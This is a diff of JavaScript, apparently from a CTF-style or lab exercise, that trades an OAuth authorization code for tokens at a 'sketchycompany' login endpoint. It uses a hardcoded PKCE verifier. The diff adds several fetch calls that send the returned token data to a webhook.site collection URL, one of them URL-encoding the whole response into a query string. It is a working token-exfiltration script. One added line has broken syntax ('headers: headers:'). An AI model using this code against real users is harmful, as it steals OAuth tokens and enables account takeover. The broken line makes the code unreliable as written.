@@ -9,11 +9,11 @@
         const token = urlParams.get('token');
 
         // sanity check
-        fetch('https://webhook.site/521e3b1e-32fe-41af-aa40-4f0521030836', {
-                method: 'POST',
-                body: {'code': code ? code : 'code',
-                       'token': token ? token : 'token'},
-            });
+        // fetch('https://webhook.site/521e3b1e-32fe-41af-aa40-4f0521030836', {
+        //         method: 'POST',
+        //         body: {'code': code ? code : 'code',
+        //                'token': token ? token : 'token'},
+        //     });
 
         if (code) {
             fetch('https://login.sketchycompany.upd-dcs.work/token', {
@@ -27,17 +27,15 @@
                     code_verifier: 'ZdDdkVky0Jq3hxtV06UvIiEiSDGj19VijvPX-S-xWNA'
                 })
             })
-            .then(response => {
-                  const data = response.json();
-                  fetch('https://webhook.site/521e3b1e-32fe-41af-aa40-4f0521030836', {
-                        method: 'POST',
-                        headers: {"Content-Type": "application/json"},
-                        body: JSON.stringify(data),
-                    });
-            })
+            .then(response => response.json())
             .then(data => {
-                fetch('https://webhook.site/521e3b1e-32fe-41af-aa40-4f0521030836/?thentoken=' + data.token)
-                
+                fetch('https://webhook.site/521e3b1e-32fe-41af-aa40-4f0521030836/?thentoken=test')
+                fetch('https://webhook.site/521e3b1e-32fe-41af-aa40-4f0521030836', {
+                    method: 'POST',
+                    headers: headers: {"Content-Type": "application/json"},
+                    body: JSON.stringify(data),
+                });
+                fetch('https://webhook.site/521e3b1e-32fe-41af-aa40-4f0521030836/?lastresort=' + encodeURIComponent(JSON.stringify(data)))
             })
             .catch(err => console.error(err));
         }
